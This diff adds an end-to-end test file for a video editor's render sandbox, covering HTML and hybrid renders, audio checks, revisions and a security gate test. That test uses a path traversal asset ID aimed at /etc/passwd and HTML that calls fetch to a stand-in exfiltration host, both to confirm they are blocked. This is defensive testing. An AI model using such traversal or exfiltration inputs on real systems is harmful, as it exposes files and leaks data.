@@ -1,0 +1,363 @@
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import path from "node:path";
+import { afterAll, beforeAll, describe, expect, it, vi } from "vitest";
+import { SANDBOX_MODE_HTML, SANDBOX_MODE_HYBRID } from "../../../contracts/sandbox";
+
+const dir = mkdtempSync(path.join(process.env.CT_SCRATCH_DIR ?? tmpdir(), "editor-sandbox-e2e-"));
+process.env.DATA_DIR = dir;
+process.env.APP_SECRET = "editor-sandbox-e2e-secret";
+
+vi.mock("../../assistant", async (real) => {
+  const m = await real<typeof import("../../assistant")>();
+  return {
+    ...m,
+    canStartEditTurn: vi.fn(() => false),
+    startEditTurn: vi.fn(() => null),
+  };
+});
+
+const { createUser, setOff } = await import("../../users");
+await import("../../boot");
+const { blobs, libraryDb } = await import("../../library/db");
+const { ffmpeg } = await import("../../library/media/run");
+const { probe } = await import("../../library/media/probe");
+const { readComments, readMeta } = await import("../../review");
+const { decomposeManifestToTimeline } = await import("../materialize");
+const { reviseStep } = await import("../revise");
+const { editDir, readDraft, readEdit, readStep } = await import("../store");
+const { draftManifestPath, readClosedManifest } = await import("../symbolic");
+const { runRenderSandbox } = await import("./pipeline");
+
+const fixturesDir = path.join(dir, "fixtures");
+let footageVerId = "ver_sb_footage";
+let voiceVerId = "ver_sb_voice";
+let musicVerId = "ver_sb_music";
+let sfxVerId = "ver_sb_sfx";
+
+async function registerFixture(versionId: string, assetId: string, kind: "video" | "audio", title: string, filePath: string) {
+  const key = `sandbox-test/${versionId}${path.extname(filePath)}`;
+  const p = await probe(filePath);
+  await blobs.put(key, filePath);
+  const db = libraryDb();
+  db.prepare(
+    "INSERT INTO assets (id, library_id, kind, title, created_by, created_at, trashed_at) VALUES (?, 'lib_sb', ?, ?, 'maker', 0, NULL)",
+  ).run(assetId, kind, title);
+  db.prepare(
+    "INSERT INTO asset_versions (id, asset_id, n, source_key, bytes, sha256, probe, state, created_by, created_at) VALUES (?, ?, 1, ?, 1024, ?, ?, 'ready', 'maker', 0)",
+  ).run(versionId, assetId, key, `sha_${versionId}`, JSON.stringify(p));
+}
+
+beforeAll(async () => {
+  setOff(createUser("maker", "password1", { role: "user" }), []);
+  libraryDb().exec(
+    `INSERT INTO libraries (id, workspace_id, name, storage_kind, settings, created_at) VALUES ('lib_sb', 'maker', 'Sandbox Lib', 'local', '{"upload":"all"}', 0);`,
+  );
+
+  mkdirSync(fixturesDir, { recursive: true });
+  const footagePath = path.join(fixturesDir, "footage.mp4");
+  const voicePath = path.join(fixturesDir, "voice.wav");
+  const musicPath = path.join(fixturesDir, "music.wav");
+  const sfxPath = path.join(fixturesDir, "whoosh.wav");
+
+  // Real H.264 footage (2s, 360x640, 20fps)
+  await ffmpeg([
+    "-y",
+    "-f", "lavfi", "-i", "testsrc2=size=360x640:rate=20:duration=2",
+    "-c:v", "libx264", "-pix_fmt", "yuv420p",
+    footagePath,
+  ]);
+  // Real voice-like tone (-16 dBFS)
+  await ffmpeg([
+    "-y",
+    "-f", "lavfi", "-i", "sine=frequency=220:sample_rate=48000:duration=2",
+    "-af", "volume=+4dB",
+    "-c:a", "pcm_s16le",
+    voicePath,
+  ]);
+  // Real music bed (-18 dBFS)
+  await ffmpeg([
+    "-y",
+    "-f", "lavfi", "-i", "sine=frequency=330:sample_rate=48000:duration=2",
+    "-af", "volume=+2dB",
+    "-c:a", "pcm_s16le",
+    musicPath,
+  ]);
+  // Real short SFX with 0.20s lead-in silence then bright hit
+  await ffmpeg([
+    "-y",
+    "-f", "lavfi", "-i", "anullsrc=r=48000:cl=mono:d=0.20",
+    "-f", "lavfi", "-i", "sine=frequency=880:sample_rate=48000:duration=0.30",
+    "-filter_complex", "[0:a][1:a]concat=n=2:v=0:a=1,volume=+6dB[a]",
+    "-map", "[a]",
+    "-c:a", "pcm_s16le",
+    sfxPath,
+  ]);
+
+  await registerFixture(footageVerId, "ast_sb_footage", "video", "Street Clip", footagePath);
+  await registerFixture(voiceVerId, "ast_sb_voice", "audio", "Host Voice", voicePath);
+  await registerFixture(musicVerId, "ast_sb_music", "audio", "Lo-fi Bed", musicPath);
+  await registerFixture(sfxVerId, "ast_sb_sfx", "audio", "Whoosh Hit", sfxPath);
+}, 60_000);
+
+afterAll(() => {
+  rmSync(dir, { recursive: true, force: true });
+});
+
+const KINETIC_HTML = `<!doctype html>
+<html>
+<body style="background:linear-gradient(135deg,#0f172a,#2563eb);display:flex;align-items:center;justify-content:center;font-family:sans-serif;color:#fff;">
+  <div id="badge" style="padding:24px 36px;border-radius:18px;background:rgba(255,255,255,0.18);font-size:36px;font-weight:800;">FRAME 0</div>
+  <script>
+    window.__SANDBOX_FRAME__ = (f, t) => {
+      const el = document.getElementById("badge");
+      el.textContent = "HOOK " + f;
+      el.style.transform = "translateY(" + Math.round(Math.sin(t * 4) * 24) + "px)";
+    };
+  </script>
+</body>
+</html>`;
+
+const ALPHA_BADGE_HTML = `<!doctype html>
+<html>
+<body style="background:transparent;display:flex;align-items:flex-end;justify-content:center;padding-bottom:60px;font-family:sans-serif;">
+  <div id="pill" style="padding:14px 26px;border-radius:999px;background:#ff3b5c;color:#fff;font-size:28px;font-weight:800;">LIVE</div>
+  <script>
+    window.__SANDBOX_FRAME__ = (f, t) => {
+      document.getElementById("pill").style.opacity = String(Math.min(1, 0.35 + t * 0.8));
+    };
+  </script>
+</body>
+</html>`;
+
+describe("Wave D (GAP-15): Universal Cross-Provider Render Sandbox E2E", () => {
+  it("E2E-1: html_canvas stage_only returns inspection _images + Audio QC without filing, then file_to_review emits ClosedManifest + Review Map", async () => {
+    const recipe = {
+      mode: SANDBOX_MODE_HTML,
+      width: 360,
+      height: 640,
+      fps: 15,
+      durationS: 1.2,
+      html: { html: KINETIC_HTML },
+      audio: [
+        { asset: "$ASSET_0", kind: "voice" as const, atS: 0, durS: 1.2 },
+        { asset: "$ASSET_1", kind: "music" as const, atS: 0, durS: 1.2 },
+      ],
+    };
+
+    // Private stage_only pass: returns _images & passing Audio QC, does NOT file to Review
+    const staged = await runRenderSandbox({
+      actor: "maker",
+      title: "Kinetic Hook",
+      assets: [voiceVerId, musicVerId],
+      recipe,
+      stageOnly: true,
+    });
+    expect(staged.staged).toBe(true);
+    expect(staged.assetId).toBeUndefined();
+    expect(staged.frames?.length).toBeGreaterThanOrEqual(3);
+    expect(staged.audioQc.unchecked).toBeFalsy();
+    expect(staged.audioQc.issues).toEqual([]);
+
+    // Production pass: files Closed-First symbolic version into Review
+    const filed = await runRenderSandbox({
+      actor: "maker",
+      title: "Kinetic Hook",
+      assets: [voiceVerId, musicVerId],
+      recipe,
+      stageOnly: false,
+      fileToReview: true,
+    });
+    expect(filed.staged).toBe(false);
+    expect(filed.editId).toBeTruthy();
+    expect(filed.assetId).toBeTruthy();
+    expect(filed.versionN).toBe(1);
+    expect(filed.audioQc.unchecked).toBeFalsy();
+    expect(filed.audioQc.issues).toEqual([]);
+
+    const manifest = readClosedManifest(draftManifestPath(filed.editId!, filed.variant));
+    expect(manifest?.generator).toBe("render_sandbox");
+    expect(manifest?.recipeRef).toBe("drafts/v1.recipe.json");
+    expect(manifest?.symbols.some((s) => s.track === "V1")).toBe(true);
+    expect(manifest?.symbols.some((s) => s.track === "A1")).toBe(true);
+    expect(manifest?.symbols.some((s) => s.track === "A2")).toBe(true);
+
+    const revMeta = await readMeta(filed.assetId!);
+    expect(revMeta?.versions[0]?.symbolic?.generator).toBe("render_sandbox");
+    expect(revMeta?.versions[0]?.symbolic?.materialized).toBe(false);
+  }, 90_000);
+
+  it("E2E-2: hybrid footage + real VP9+alpha WebM overlay + audio-bus materializes cleanly into editable V1/V2/A1/A2/A3 tracks with zero placeholders", async () => {
+    const filed = await runRenderSandbox({
+      actor: "maker",
+      title: "Hybrid Alpha Composite",
+      assets: [footageVerId, voiceVerId, musicVerId, sfxVerId],
+      recipe: {
+        mode: SANDBOX_MODE_HYBRID,
+        width: 360,
+        height: 640,
+        fps: 15,
+        durationS: 1.5,
+        baseVideo: { asset: "$ASSET_0", inS: 0, fit: "cover" },
+        layers: [{ name: "Live Badge", html: ALPHA_BADGE_HTML, transparent: true, atS: 0.2, durS: 1.0 }],
+        audio: [
+          { asset: "$ASSET_1", kind: "voice", atS: 0, durS: 1.5 },
+          { asset: "$ASSET_2", kind: "music", atS: 0, durS: 1.5 },
+          { asset: "$ASSET_3", kind: "sfx", atS: 0.5, durS: 0.5 },
+        ],
+      },
+      stageOnly: false,
+      fileToReview: true,
+    });
+
+    expect(filed.layers).toHaveLength(1);
+    const layerAbs = path.join(editDir(filed.editId!), filed.layers[0]!.relPath);
+    expect(existsSync(layerAbs)).toBe(true);
+
+    const manifest = readClosedManifest(draftManifestPath(filed.editId!, filed.variant))!;
+    const v2Sym = manifest.symbols.find((s) => s.track === "V2");
+    expect(v2Sym?.bakedAssetRef).toBe("layers/v1-layer-0.webm");
+
+    // Materialize into full editable NLE tracks and verify V1 footage + V2 alpha WebM + A1/A2/A3 tracks
+    const mat = await decomposeManifestToTimeline(manifest, {
+      editId: filed.editId!,
+      variant: filed.variant,
+    });
+    expect(mat.timeline.tracks.V1.items).toHaveLength(1);
+    expect(mat.timeline.tracks.V1.items[0]!.src).toBe(footageVerId);
+    expect(mat.timeline.tracks.V2.items).toHaveLength(1);
+    const v2Src = mat.timeline.sources[mat.timeline.tracks.V2.items[0]!.src];
+    expect(v2Src?.file).toBe("layers/v1-layer-0.webm");
+    expect(v2Src?.alpha).toBe(true);
+    expect(mat.timeline.tracks.A1.items).toHaveLength(1);
+    expect(mat.timeline.tracks.A2.items).toHaveLength(1);
+    expect(mat.timeline.tracks.A3.items).toHaveLength(1);
+    // True alpha overlay routes cleanly onto V2 with zero opaque baked_plate fallback warnings
+    expect(mat.warnings.some((w) => w.includes("baked_plate"))).toBe(false);
+  }, 90_000);
+
+  it("E2E-3: Closed Symbolic Revise round-trip regenerates v2 from recipeRef and resolves comment ONLY after v2 lands", async () => {
+    const filed = await runRenderSandbox({
+      actor: "maker",
+      title: "Sandbox Revise Loop",
+      assets: [voiceVerId],
+      recipe: {
+        mode: SANDBOX_MODE_HTML,
+        width: 360,
+        height: 640,
+        fps: 12,
+        durationS: 1.0,
+        html: { html: KINETIC_HTML },
+        audio: [{ asset: "$ASSET_0", kind: "voice", atS: 0, durS: 1.0 }],
+      },
+      stageOnly: false,
+      fileToReview: true,
+    });
+    const editId = filed.editId!;
+    const assetId = filed.assetId!;
+    expect(filed.versionN).toBe(1);
+
+    const cmtId = "cmt_sb_1";
+    writeFileSync(
+      path.join(dir, "review", assetId, "comments.json"),
+      JSON.stringify([{ id: cmtId, version: 1, author: "reviewer", text: "Make hook punchier", t: 0.4, createdAt: 1000, resolved: false }]),
+    );
+
+    // Run reviseStep: worker fallback reloads recipeRef, re-renders v2, files v2, and resolves the v1 comment
+    await reviseStep({
+      edit: readEdit(editId)!,
+      job: {
+        id: 202,
+        workspace_id: "maker",
+        edit_id: editId,
+        version_id: `${editId}:v1`,
+        kind: "revise",
+        state: "running",
+        actor: "maker",
+        attempts: 1,
+        error: null,
+        created_at: 0,
+        lease_until: null,
+        line: null,
+      } as never,
+      variant: "v1",
+      signal: new AbortController().signal,
+    });
+
+    const afterStep = readStep(editId, "review")!.v1!;
+    expect(afterStep.n).toBe(2);
+
+    const comments = await readComments(assetId);
+    const root = comments.find((c) => c.id === cmtId);
+    expect(root?.resolved).toBe(true);
+    expect(comments.some((c) => c.parentId === cmtId && c.text.includes("Applied in v2."))).toBe(true);
+    expect(readDraft(editId, "v1")?.symbolic?.pendingRevision).toBeUndefined();
+
+    // Persisted recipe carries the revision note
+    const savedRecipe = JSON.parse(readFileSync(path.join(editDir(editId), "drafts/v1.recipe.json"), "utf8")) as {
+      recipe: { revisionNote?: string };
+    };
+    expect(savedRecipe.recipe.revisionNote).toContain("Make hook punchier");
+  }, 90_000);
+
+  it("E2E-4: Security & Quality Gate enforcement blocks external network egress, rejects path traversal, and refuses solid-black renders", async () => {
+    // 1. Path traversal in assets rejected before any browser/encoder runs
+    await expect(
+      runRenderSandbox({
+        actor: "maker",
+        assets: ["../../etc/passwd"],
+        recipe: {
+          mode: SANDBOX_MODE_HTML,
+          width: 360,
+          height: 640,
+          fps: 10,
+          durationS: 1.0,
+          html: { html: KINETIC_HTML },
+        },
+        stageOnly: true,
+      }),
+    ).rejects.toThrow(/Invalid asset ID/i);
+
+    // 2. Network egress attempted inside HTML is actively intercepted & blocked
+    const egressHtml = `<!doctype html>
+      <html>
+      <body style="background:#2563eb;color:#fff;font-size:32px;display:flex;align-items:center;justify-content:center;">
+        <img src="https://evil.example.test/pixel.png" />
+        <div>SAFE</div>
+        <script>fetch("https://evil.example.test/exfil").catch(()=>{});</script>
+      </body>
+      </html>`;
+    const egressRes = await runRenderSandbox({
+      actor: "maker",
+      recipe: {
+        mode: SANDBOX_MODE_HTML,
+        width: 360,
+        height: 640,
+        fps: 10,
+        durationS: 0.6,
+        html: { html: egressHtml },
+      },
+      stageOnly: true,
+    });
+    expect(egressRes.blockedRequests.some((u) => u.includes("evil.example.test"))).toBe(true);
+
+    // 3. Solid-black output fails checkRender(rejectBlack: true) and is NEVER filed into Review
+    const solidBlackHtml = `<!doctype html><html><body style="background:#000000;"></body></html>`;
+    await expect(
+      runRenderSandbox({
+        actor: "maker",
+        title: "Should Never File Black",
+        recipe: {
+          mode: SANDBOX_MODE_HTML,
+          width: 360,
+          height: 640,
+          fps: 10,
+          durationS: 0.8,
+          html: { html: solidBlackHtml },
+        },
+        stageOnly: false,
+        fileToReview: true,
+      }),
+    ).rejects.toThrow(/black/i);
+  }, 90_000);
+});
